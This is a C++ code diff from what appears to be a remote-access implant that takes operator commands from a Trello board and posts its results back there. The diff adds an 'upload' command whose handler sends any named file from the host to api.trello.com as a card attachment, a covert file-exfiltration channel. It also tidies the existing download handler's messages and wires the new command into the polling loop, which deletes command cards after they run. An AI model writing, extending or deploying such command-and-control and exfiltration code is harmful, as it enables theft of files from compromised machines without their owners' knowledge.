@@ -302,7 +302,7 @@ static void HandleDownload(const std::string& filePath, const std::string& resLi
 
     std::string cardId = CreateTrelloCard(resListId, command.substr(0, 50));
     if (cardId.empty()) {
-        PostResults(command, "Failed to create result card for upload.", resListId);
+        PostResults(command, "Failed to create result card for download.", resListId);
         return;
     }
 
@@ -311,7 +311,27 @@ static void HandleDownload(const std::string& filePath, const std::string& resLi
         PostResults(command, "Failed to upload attachment to Trello.", resListId);
         return;
     }
-    std::cout << "Attachment uploaded successfully." << std::endl;
+    std::cout << "Download attachment uploaded successfully." << std::endl;
+}
+
+static void HandleUpload(const std::string& filePath, const std::string& resListId) {
+    std::string command = "upload " + filePath;
+    std::string cardId = CreateTrelloCard(resListId, command.substr(0, 50));
+    if (cardId.empty()) {
+        PostResults(command, "Failed to create result card for upload.", resListId);
+        return;
+    }
+
+    std::string attachUrl;
+    std::string error;
+    if (!UploadFileToTrello(filePath, cardId, attachUrl, error)) {
+        PostResults(command, error, resListId);
+        HttpDelete(L"api.trello.com", BuildPath("/1/cards/" + cardId).c_str());
+        return;
+    }
+
+    std::cout << "[+] Upload complete. Card ID: " << cardId
+              << " First attachment: " << attachUrl << std::endl;
 }
 
 // ------------------------------------------------------------
@@ -366,6 +386,10 @@ void CommandPollingLoop(const std::string& cmdListId, const std::string& resList
             }
             else if (command.rfind("!download ", 0) == 0) {
                 HandleDownload(command.substr(10), resListId);
+                DeleteCommandCard(cmdId);
+            }
+            else if (command.rfind("upload ", 0) == 0) {
+                HandleUpload(command.substr(7), resListId);
                 DeleteCommandCard(cmdId);
             }
             else if (g_sessionActive) {
